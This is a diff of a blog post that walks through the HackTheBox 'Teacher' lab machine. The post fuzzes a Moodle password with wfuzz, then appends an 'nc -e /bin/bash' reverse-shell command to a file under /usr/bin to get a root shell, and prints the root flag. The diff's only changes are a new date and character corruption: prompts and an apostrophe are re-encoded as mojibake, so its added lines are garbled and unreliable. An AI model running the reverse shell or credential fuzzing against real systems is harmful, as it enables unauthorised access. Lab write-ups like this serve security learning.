@@ -1,7 +1,7 @@
 ---
 title: "Hackthebox Teacher Walkthrough"
 description: "Hackthebox Teacher Walkthrough"
-date: 2025-07-01
+date: 2026-12-27 19:33:27 +0530
 categories: [Walkthrough]
 tags: [hackthebox,Teacher,Walkthrough,Linux]
 image :
@@ -16,8 +16,8 @@ image :
 - First we start with the nmap scan
 
 ```
-┌──(kali㉿kali)-[~]
-└─$ nmap -sC -sV -p- 10.10.10.153 --min-rate=4000
+â”Œâ”€â”€(kaliã‰¿kali)-[~]
+â””â”€$ nmap -sC -sV -p- 10.10.10.153 --min-rate=4000
 PORT   STATE SERVICE VERSION
 80/tcp open  http    Apache httpd 2.4.25 ((Debian))
 ```
@@ -55,7 +55,7 @@ I forgot the last charachter of my password. The only part I remembered is Th4C0
 - to find the missing last character i fuzz the Moodle login with `wfuzz` and a special-characters wordlist , watching for a different response size . the `#` character comes back with a different length , so that is our character .
 
 ```
-└─$ wfuzz -u http://teacher.htb/moodle/login/index.php -d 'anchor=&username=Giovanni&password=Th4C00lTheachaFUZZ' -w /usr/share/seclists/Fuzzing/special-chars.txt
+â””â”€$ wfuzz -u http://teacher.htb/moodle/login/index.php -d 'anchor=&username=Giovanni&password=Th4C00lTheachaFUZZ' -w /usr/share/seclists/Fuzzing/special-chars.txt
 000000004:   303   ...   453 Ch      "#"
 ```
 
@@ -128,7 +128,7 @@ giovanni@teacher:~/work/tmp$ echo "nc -e /bin/bash 10.10.14.4 4434" >> /usr/bin/
 ```
 
 ```
-└─$ nc -nvlp 4434                                               
+â””â”€$ nc -nvlp 4434                                               
 connect to [10.10.14.4] from (UNKNOWN) [10.10.10.153] 43540
 root@teacher:~# cat root.txt
 c69f201b8dba2f6671437e2c1237bd89
@@ -138,6 +138,6 @@ c69f201b8dba2f6671437e2c1237bd89
 
 ## <span style="color: DarkSalmon;"><b># Final Thoughts</b></span>
 --------
-I hope this blog continues to be helpful in your learning journey!. If you find this blog helpful, I’d love to hear your thoughts ; my inbox is always open for feedback. Please excuse any typos, and feel free to point them out so I can correct them. Thanks for understanding and happy learning!. You can contact me on Linkedin and Twitter <br>
+I hope this blog continues to be helpful in your learning journey!. If you find this blog helpful, Iâ€™d love to hear your thoughts ; my inbox is always open for feedback. Please excuse any typos, and feel free to point them out so I can correct them. Thanks for understanding and happy learning!. You can contact me on Linkedin and Twitter <br>
 [linkdin](https://www.linkedin.com/in/hitesh-sharma-413862245/) <br>
 [Twitter](https://x.com/Archtrmntor)<br>
